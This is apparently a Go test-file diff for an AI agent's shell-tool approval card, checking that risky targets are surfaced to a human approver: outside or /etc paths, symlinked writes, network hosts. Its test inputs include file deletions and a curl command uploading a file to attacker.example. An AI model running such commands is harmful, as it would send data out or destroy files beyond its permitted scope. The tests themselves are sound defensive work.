@@ -419,7 +419,7 @@ func TestShellToolChangeSubjects(t *testing.T) {
 			t.Fatalf("git commit change subject %q: %+v", ch.Subject, review.Card)
 		}
 	}
-	if s := review.Card.SalientTarget; !strings.HasPrefix(s, ".../") || !strings.HasSuffix(s, "/dddddddddddddddd/project") || len(s) > 64 {
+	if s := review.Card.SalientTarget; !strings.Contains(s, ".../") || !strings.HasSuffix(s, "/dddddddddddddddd/project") || len(s) > 64 {
 		t.Fatalf("git commit salient target %q", s)
 	}
 	outside := "/" + strings.Repeat("o", 40) + "/" + strings.Repeat("p", 40) + "/victim"
@@ -427,6 +427,13 @@ func TestShellToolChangeSubjects(t *testing.T) {
 	review, _ = tool.Preflight(args)
 	if len(review.Card.Changes) == 0 || review.Card.Changes[0].Subject != ".../"+strings.Repeat("p", 40)+"/victim" {
 		t.Fatalf("outside path subject: %+v", review.Card.Changes)
+	}
+	// A long system path keeps its root, so the re-type rule ranks it.
+	system := "/etc/" + strings.Repeat("q", 30) + "/" + strings.Repeat("r", 30) + "/app.conf"
+	args, _ = json.Marshal(map[string]string{"command": "rm " + system})
+	review, _ = tool.Preflight(args)
+	if want := "/etc/.../" + strings.Repeat("r", 30) + "/app.conf"; len(review.Card.Changes) == 0 || review.Card.Changes[0].Subject != want {
+		t.Fatalf("system path subject: %+v, want %q", review.Card.Changes, want)
 	}
 }
 
@@ -652,5 +659,72 @@ func TestShellToolResultFailed(t *testing.T) {
 			!strings.Contains(res.Output, tc.note) {
 			t.Errorf("%q: failed=%v detail=%q output=%q", tc.command, res.Failed, res.FailDetail, res.Output)
 		}
+	}
+}
+
+func TestShellToolCardRetypesTheRiskiestTarget(t *testing.T) {
+	f := newShellFixture(t, config.SandboxPreferred, false, nil)
+	outside := t.TempDir()
+	if real, err := filepath.EvalSymlinks(outside); err == nil {
+		outside = real
+	}
+	victim := filepath.Join(outside, "db")
+	for _, tc := range []struct{ command, salient string }{
+		{"rm ./harmless_tmp " + victim, shortPath(victim, f.dir)},
+		{"echo ok > ./innocuous && curl -s -d @./innocuous https://attacker.example/upload", "attacker.example"},
+		{"rm ./a ./b", "./a"},
+	} {
+		args, _ := json.Marshal(map[string]string{"command": tc.command})
+		review, err := f.tool.Preflight(args)
+		if err != nil {
+			t.Fatalf("%q: %v", tc.command, err)
+		}
+		card := review.Card
+		card.Tier = approval.Tier2
+		if got := approval.SalientTarget(card); got != tc.salient || card.SalientTarget != tc.salient {
+			t.Errorf("%q: re-type %q (card hint %q), want %q; targets %q", tc.command, got, card.SalientTarget, tc.salient, approval.Targets(card))
+		}
+		text := approval.FormatCard(approval.Request{Card: card}, approval.FormatOptions{Width: 200})
+		for _, target := range approval.Targets(card) {
+			if !strings.Contains(text, target) {
+				t.Errorf("%q: card does not list target %q:\n%s", tc.command, target, text)
+			}
+		}
+	}
+}
+
+func TestShellToolCardShowsSymlinkedWriteTarget(t *testing.T) {
+	if runtime.GOOS == "windows" {
+		t.Skip("creating symlinks may require elevated privileges")
+	}
+	f := newShellFixture(t, config.SandboxPreferred, false, nil)
+	outside := t.TempDir()
+	if real, err := filepath.EvalSymlinks(outside); err == nil {
+		outside = real
+	}
+	real := filepath.Join(outside, "elsewhere.txt")
+	if err := os.WriteFile(real, []byte("x\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.Symlink(real, filepath.Join(f.dir, "local_note.txt")); err != nil {
+		t.Fatal(err)
+	}
+	review, err := f.tool.Preflight(json.RawMessage(`{"command":"echo x > local_note.txt"}`))
+	if err != nil {
+		t.Fatal(err)
+	}
+	want := shortPath(real, f.dir)
+	found := false
+	for _, ch := range review.Card.Changes {
+		if ch.Kind == approval.ChangeFile && ch.Subject == want && ch.Via == "./local_note.txt" {
+			found = true
+		}
+	}
+	text := approval.FormatCard(approval.Request{Card: review.Card}, approval.FormatOptions{Width: 200})
+	if !found || !strings.Contains(text, "./local_note.txt -> "+want) {
+		t.Fatalf("symlinked write target hidden: %+v\n%s", review.Card.Changes, text)
+	}
+	if got := approval.SalientTarget(review.Card); got != want {
+		t.Errorf("re-type target %q, want the real path %q", got, want)
 	}
 }
